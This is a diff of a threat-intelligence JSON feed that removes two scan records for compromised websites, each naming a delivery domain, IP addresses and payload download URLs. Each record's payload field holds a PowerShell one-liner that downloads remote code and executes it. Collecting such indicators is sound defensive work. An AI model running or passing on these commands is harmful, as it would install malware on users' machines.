@@ -11435,53 +11435,5 @@
     ],
     "ReportId": "cmx1559xz06ed0omlyyfxdl0z",
     "ScannedAt": "2026-11-29T01:08:57.427000+00:00"
-  },
-  {
-    "UrlDomain": "www.rosymugno.com",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "89.46.105.67"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/ebef772dcd64b5e4",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/ebef772dcd64b5e4'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/ebef772dcd64b5e4"
-    ],
-    "ReportId": "cmx14urcq06b00omlaqn735w1",
-    "ScannedAt": "2026-11-29T01:00:46.764000+00:00"
-  },
-  {
-    "UrlDomain": "delordcosmetics.com",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "91.108.98.237"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/f56be45e46ee6638",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=e10ef8de19605c32100e813253d3d24e5d4bc2d679abf1a5&amp;_v=29931896",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/f56be45e46ee6638'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/f56be45e46ee6638"
-    ],
-    "ReportId": "cmx14qlbl06850omlz2oaz287",
-    "ScannedAt": "2026-11-29T00:57:32.305000+00:00"
   }
 ]
